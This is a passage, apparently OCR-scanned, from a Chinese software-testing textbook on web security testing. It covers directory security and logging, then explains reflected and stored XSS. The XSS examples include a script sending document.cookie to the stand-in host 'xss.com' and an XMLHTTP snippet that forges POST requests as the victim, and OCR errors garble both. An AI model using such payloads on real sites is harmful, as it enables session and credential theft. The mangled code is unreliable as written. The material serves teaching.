@@ -1,0 +1,51 @@
+软件测试方法和技术(第4版)
+识符、会话存储状态等的安全性。
+
+(6) 目录安全性。Web 的目录安全也是不容忽视的。如果 Web 程序或 Web 服务器的处
+理不适当,可以通过简单的 URL 替换和推测 ,使整个 Web 目录暴露出来,带来严重的安全隐
+患。可以采用某些方法将这种隐患降低到最小程度,如每个目录下都存在 index. htm ,以及严
+格设定 Web 服务器的目录访问权限。
+
+(7) 操作留痕。为了保证 Web 应用系统的安全性,日志文件是至关重要的。需要测试相
+关信息是否写进入了日志文件 ,是否可追踪。
+
+XSS 可以让攻击者在页面访问者的浏览器中执行 JavaScript 脚本,从而可以获得用户
+会话的安全信息、插入恶意的信息或植入病毒等。按照注入的途径,一般分为三种一一反
+射(Reflected)、基于 DOM 文档对象模型(DOM-based)和存储(store) 。
+
+Reflected XSS 指当表单中输入的内容,提交到服务器后未经过安全检查或重新编码，
+立即显示在返回的页面上,同时执行恶意的脚本。攻击者利用一些存在漏洞的网站上的表
+单 ,构造一些含有恶意代码的 URL,当这个 URL 被单击时,站点将遭受攻击。例如,在搜
+索的关键字文本框中输入:
+
+< script > var + img = new + Image(); img. src = "http://xss. com/"g% 20 + $% 20document. cookie;
+
+</script>
+
+这个页面没有过滤和处理该字符串,作为关键字的这段代码,直接回显在搜索结果页
+面上,就变成了
+
+img. src = "http://xss.com/" + document. cookie; 。
+
+恶意者将搜索结果页面的 link 发给其他人,被单击后,执行的结果会将该网站路径下
+的 Cookie 发送到 http://xss.com,从而暴露了安全信息(如 Cookie 保存的用户名、密码) 。
+
+Stored XSS 的机理类似于基于反射的XSS,只是它是将攻击代码提交到了服务器端
+的数据库或文件系统中。不用构造一个 URL,而是保存在一篇文章或一个论坛帖子中,从
+而使得访问该页面的用户都有可能受到攻击。
+
+举例来说,在论坛的帖子中包含以下代码 :
+
+var objHTTP, strResult; objHTTP = new RctiveXObject('Microsoft. XMLHTTP') ;
+
+objHTTP. Open( 'P0ST'，"<某个表单指向的 action >",false);
+
+objHTTP. setRequestHeader( 'Content - TYpe'，'application/x- www- form- urlencoded');
+
+objHTTP. send( "<构造的请求内容>"); strResult = objHTTP. responseText;
+
+当其他用户访问该文章时,这里的脚本就会被执行,而且是以当前用户的身份执行的。
+因为使用 XMLHttpRequest()时会同时发出用户的 Cookie,从而可以获得当前用户的权限。
+
+假设我们有个名为 http://www. mysite. com 的站点,用户登录后会进入一个欢迎页
+面 welcome. html,welcome 页面包含以下一段代码 :
